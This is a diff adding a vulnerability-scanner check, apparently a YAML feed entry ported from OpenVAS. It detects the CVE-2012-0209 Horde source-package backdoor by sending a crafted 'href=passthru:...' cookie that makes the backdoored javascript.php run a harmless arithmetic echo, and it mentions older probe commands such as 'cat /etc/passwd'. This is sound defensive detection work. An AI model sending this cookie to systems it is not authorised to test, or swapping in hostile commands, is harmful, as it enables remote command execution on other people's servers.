@@ -1,0 +1,106 @@
+# Horde 3.3.12 source package backdoor — CVE-2012-0209
+#
+# The Horde FTP server was compromised between 2011-11-02 and 2012-02-07 and
+# the horde-3.3.12, horde-webmail-1.2.10 and Horde Groupware packages shipped
+# a backdoored services/javascript.php: the "href" cookie holds
+# "<function>:<argument>" and the function is called with the argument, so
+# "passthru:<command>" runs a shell command (Metasploit horde_href_backdoor
+# uses the same cookie; the output of the command is returned in the page).
+#
+# Detection: GET <dir>/services/javascript.php?app=horde&file=open_calendar.js
+# with Cookie: href=passthru:echo NOCTIS$((A*B)), A and B random six-digit
+# numbers. Only a shell evaluating the arithmetic produces NOCTIS<A*B>: the
+# product never appears in the request, so a page that reflects the cookie
+# (or strips the $, ( and ) characters) is not reported. Nothing is written.
+#
+# Improvements over the source NASL:
+#   - Benign computed marker instead of the NASL's generic command table
+#     (id, cat /etc/passwd...), with an exact-product match: no reflection FP.
+#   - The NASL only tries the location its product detection found; the feed
+#     walks the usual install paths (/horde, /, /webmail, /groupware) itself.
+#   - The evidence carries the marker only, not the page.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_horde_backdoor_51989.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.103423, GPL-2.0-only).
+uid: 5d3f7a12-6b8e-4c41-9a07-e2c1d84b3f56
+name: "Horde backdoored source package command execution (CVE-2012-0209)"
+description: |
+  Tests for the backdoor that shipped in the Horde 3.3.12, Horde Webmail
+  1.2.10 and Horde Groupware source packages published between 2 November
+  2011 and 7 February 2012. The backdoored services/javascript.php reads an
+  href cookie of the form function:argument and calls the function, so the
+  passthru function runs a shell command. The feed requests javascript.php,
+  under /horde, the web root, /webmail and /groupware, with the cookie
+  passthru:echo NOCTIS$((A*B)) where A and B are random six-digit numbers.
+  Finding NOCTIS followed by the product in the reply proves that the server
+  ran the command: the product does not appear in the request, so a server
+  that merely reflects the cookie is not reported. Nothing is written on the
+  target.
+cves: [CVE-2012-0209]
+cvss: 7.5
+severity: high
+category: rce
+confidence_base: 0.25
+tags: [horde, php, backdoor, supply-chain, rce, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2012-0209"
+  - "http://lists.horde.org/archives/announce/2012/000749.html"
+  - "http://eromang.zataz.com/2012/02/15/cve-2012-0209-horde-backdoor-analysis/"
+  - "https://www.securityfocus.com/bid/51989"
+  # OpenVAS/Greenbone NASL 2012/gb_horde_backdoor_51989.nasl (GPL-2.0-only)
+
+steps:
+  - id: proof
+    action: script
+    code: |
+      let a = rand_int(100000, 999999);
+      let b = rand_int(100000, 999999);
+      #{
+        marker: "NOCTIS" + (a * b),
+        cookie: "href=passthru:echo NOCTIS$((" + a + "*" + b + "))"
+      }
+    store_as: proof
+
+  - id: init-resp
+    action: set_var
+    var_name: resp
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/horde", "", "/webmail", "/groupware"]
+
+  - id: exploit
+    action: http_request
+    method: GET
+    path: "{{dir}}/services/javascript.php?app=horde&file=open_calendar.js"
+    port: "{{port}}"
+    headers:
+      Cookie: "{{proof.cookie}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: resp
+
+  - id: marker-check
+    action: script
+    code: |
+      if type_of(resp.body) == "string" && egrep(proof.marker + "([^0-9]|$)", resp.body) != "" {
+        proof.marker
+      } else { "" }
+    store_as: rce_marker
+
+  - id: detect
+    action: match
+    source: rce_marker
+    pattern: "^NOCTIS[0-9]{10,12}$"
+    on_match:
+      finding:
+        title: "Horde backdoored javascript.php executes commands from the href cookie"
+        confidence_delta: 0.70
+        qod: 97
+        evidence: "GET {{dir}}/services/javascript.php with Cookie href=passthru:echo NOCTIS$((A*B)) returned {{rce_marker}}, the product of two random numbers that appear nowhere in the request (CVE-2012-0209)."
+        remediation: "Replace the Horde installation with a clean release (3.3.13 / Webmail 1.2.11 or later, downloaded after the 7 February 2012 repackaging) and treat the server as compromised."
+      stop: true
